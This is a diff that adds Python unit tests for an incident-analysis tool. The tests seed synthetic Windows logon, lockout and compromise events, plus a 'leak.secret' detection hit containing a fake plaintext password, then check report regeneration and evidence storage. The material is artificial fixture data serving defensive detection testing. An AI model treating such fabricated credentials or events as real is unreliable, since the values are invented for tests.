+        # 2) Production analysis persists Stage D tables AND storage_compact preserves them byte-for-byte!
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        src = Path(tmp) / "src"
+        build_case(src)
+        ed = Path(tmp) / "case" / "entities"
+        stream_copy(src, ed)
+        out = Path(tmp) / "out"
+        out.mkdir()
+        an = analyzers.discover(None)["incident"]
+        an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
+
+        dbp = ed / "mapper.db"
+        before = behaviour.read_behaviour_ro(dbp)
+        self.assertIsNotNone(before)
+        self.assertTrue(before["explanations"], "production analysis must persist ev_explanation rows!")
+
+        def _dump_d():
+            c = sqlite3.connect(f"file:{dbp.as_posix()}?mode=ro", uri=True)
+            try:
+                return {t: c.execute(f"SELECT * FROM {t}").fetchall() for t in behaviour.STAGE_D_TABLES}
+            finally:
+                c.close()
+
+        snap_before = _dump_d()
+        storage_compact.compact_mapper_db(ed)
+        self.assertEqual(_dump_d(), snap_before,
+                         "storage_compact MUST preserve ev_behaviour, ev_origin, ev_explanation byte-for-byte!")
+
+    def test_09_stored_v59_stale_straddling_lockout_regenerates_at_v60(self):
+        """Addition #1 (real workbench._report_is_valid_current + incident.Incident().analyze + workspace.read + PDF):
+        A stored v59 report and ws_snapshot built with the OLD 18.87 straddling-lockout artifact
+        (stale compromise_logon / fabricated t_lock endpoint and wrong counts) -> rejected at v60,
+        regenerates cleanly, and refreshed MD/HTML/ws_snapshot/ev_*/PDF show corrected evidence:
+        pre ends at 10 (count 2), nothing lands at 30, compromise_logon at actual post-lockout time 50 (count 1)."""
+        from voyager import analyzers, mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import pdf_report, temporal, workspace
+        from app.services import workbench as wb
+
+        self.assertGreaterEqual(incident.REPORT_VERSION, 60)
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "stale-v59"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"stale-v59","name":"Stale v59"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"CORP\\\\seed_v59"}]}', encoding="utf-8")
+
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        base_t = 1700040000.0
+        rows = [
+            # Key account CORP\seed_v59 locked out at +12, post-lockout logon onto web01 at +15 -> exposes svc_v59 at +20!
+            (base_t + 12.0, "v59_seed_lk", {
+                "t": base_t + 12.0, "sourcetype": "win · sec", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "logon", "account": "CORP\\seed_v59",
+                "target": "CORP", "code": "4740 0x0", "result": "locked", "meaning": "account locked out",
+                "ip": "198.51.100.66", "src_ip": "198.51.100.66", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "", "raw": "",
+            }),
+            (base_t + 15.0, "v59_seed_ok", {
+                "t": base_t + 15.0, "sourcetype": "win · sec", "host": "web01.example",
+                "target_host": "web01.example", "kind": "logon", "account": "CORP\\seed_v59",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.66", "src_ip": "198.51.100.66", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x660", "raw": "",
+            }),
+            (base_t + 0.0, "v59_ok_0", {
+                "t": base_t + 0.0, "sourcetype": "win · sec", "host": "app01.example",
+                "target_host": "app01.example", "kind": "logon", "account": "CORP\\svc_v59",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.65", "src_ip": "198.51.100.65", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x650", "raw": "",
+            }),
+            (base_t + 10.0, "v59_ok_10", {
+                "t": base_t + 10.0, "sourcetype": "win · sec", "host": "app01.example",
+                "target_host": "app01.example", "kind": "logon", "account": "CORP\\svc_v59",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.65", "src_ip": "198.51.100.65", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x650", "raw": "",
+            }),
+            (base_t + 30.0, "v59_lock_30", {
+                "t": base_t + 30.0, "sourcetype": "win · sec", "host": "dc01.example",
+                "target_host": "dc01.example", "kind": "logon", "account": "CORP\\svc_v59",
+                "target": "CORP", "code": "4740 0x0", "result": "locked", "meaning": "account locked out",
+                "ip": "198.51.100.65", "src_ip": "198.51.100.65", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "", "raw": "",
+            }),
+            (base_t + 50.0, "v59_ok_50", {
+                "t": base_t + 50.0, "sourcetype": "win · sec", "host": "app01.example",
+                "target_host": "app01.example", "kind": "logon", "account": "CORP\\svc_v59",
+                "target": "CORP", "code": "4624 0x0", "result": "success", "meaning": "logon type 3",
+                "ip": "198.51.100.65", "src_ip": "198.51.100.65", "src_host": "", "os_user": "",
+                "via": "NTLM", "logon_id": "0x650", "raw": "",
+            }),
+        ]
+        blob = zlib.compress("\n".join(json.dumps([t, k, e]) for t, k, e in rows).encode("utf-8"))
+        with con:
+            con.execute("INSERT INTO auth_block (run, tmin, tmax, n, data) VALUES (?, ?, ?, ?, ?)",
+                        ("seeds/01_w/raw/win__sec", base_t, base_t + 50.0, len(rows), blob))
+            con.execute("INSERT INTO anom_run VALUES (?, 'win', 'sec')", ("seeds/01_w/raw/win__sec",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"v59_c1", "seeds/01_w/raw/win__sec", base_t + 20.0, "win", "sec", "web01.example",
+                 "leak.secret", "user=CORP\\svc_v59 password=V59StalePass99! host=web01.example"),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', ?, ?, ?)",
+                        ("seeds/01_w/raw/win__sec", len(rows), base_t, base_t + 50.0))
+            # Write a STALE v59 ws_snapshot carrying the old 18.87 fabricated straddling-lockout artifact
+            con.executescript(workspace.SCHEMA)
+            stale_snap = {
+                "version": 2, "title": "Stale v59", "keys": ["web01.example"],
+                "assessment": {"chains": {"paths": [{"target": "app01.example", "t_end": int(base_t + 30.0), "status": "confirmed"}]}},
+            }
+            con.execute("INSERT OR REPLACE INTO ws_snapshot VALUES ('snapshot', ?)", (json.dumps(stale_snap),))
+        con.close()
+
+        # Write a STALE v59 incident_report.html on disk
+        (ed / "incident_report.html").write_text(
+            '<!doctype html><meta name="voyager-report" content="59"><title>Stale v59</title>'
+            + (" " * 600) + "</html>",
+            encoding="utf-8",
+        )
+
+        # Stored v59 MUST NOT be treated as valid current once Stage D bumps REPORT_VERSION to 60!
+        self.assertFalse(
+            wb._report_is_valid_current(inv, incident.REPORT_VERSION),
+            "stored v59 report with stale straddling-lockout evidence must NOT be treated as current at v60!",
+        )
+
+        # Regenerate via the real Incident analyzer!
+        an = analyzers.discover(None)["incident"]
+        an.analyze(an.events(ed), ed, {"entities_dir": str(ed), "title": "Refreshed v60"})
+
+        self.assertTrue(wb._report_is_valid_current(inv, incident.REPORT_VERSION))
+        html_txt = (ed / "incident_report.html").read_text(encoding="utf-8")
+        md_txt = (ed / "incident_report.md").read_text(encoding="utf-8")
+        self.assertIn(f'<meta name="voyager-report" content="{incident.REPORT_VERSION}">', html_txt)
+        self.assertIn("Severity ", md_txt)
+
+        # Verify refreshed ev_obs/ev_obs_occ + ws_snapshot + PDF carry the corrected witness partition!
+        ev = temporal.read_evidence_ro(dbp)
+        self.assertIsNotNone(ev)
+        pre_obs = [o for o in ev["observations"]
+                   if o["kind"] == "logon" and str(o.get("target_val") or "").lower() == "app01.example"
+                   and o["outcome"] == temporal.OUTCOME_EFFECT]
+        post_obs = [o for o in ev["observations"]
+                    if o["kind"] == "compromise_logon" and str(o.get("target_val") or "").lower() == "app01.example"]
+        self.assertEqual(len(pre_obs), 1)
+        self.assertEqual(len(post_obs), 1)
+        self.assertEqual(pre_obs[0]["t1"], base_t + 10.0)
+        self.assertEqual(pre_obs[0]["occurrences"][0][:3], (base_t + 0.0, base_t + 10.0, 2))
+        self.assertEqual(post_obs[0]["t0"], base_t + 50.0)
+        self.assertEqual(post_obs[0]["occurrences"][0][:3], (base_t + 50.0, base_t + 50.0, 1))
+        self.assertEqual(ev["hypotheses"][pre_obs[0]["obs_id"]]["status"], "impossible_before")
+        self.assertEqual(ev["hypotheses"][post_obs[0]["obs_id"]]["status"], "confirmed")
+
+        snap = workspace.read(ed)
+        self.assertIsNotNone(snap)
+        self.assertIn("behaviour", snap)
+        pdf_html = pdf_report.render_pdf_report("Refreshed v60", snap)
+        self.assertIn(f'<meta name="voyager-report" content="{incident.REPORT_VERSION}">', pdf_html)
+        self.assertNotIn(str(int(base_t + 30.0)), json.dumps((snap.get("assessment") or {}).get("chains") or {}))
+
+
+if __name__ == "__main__":
+    unittest.main()
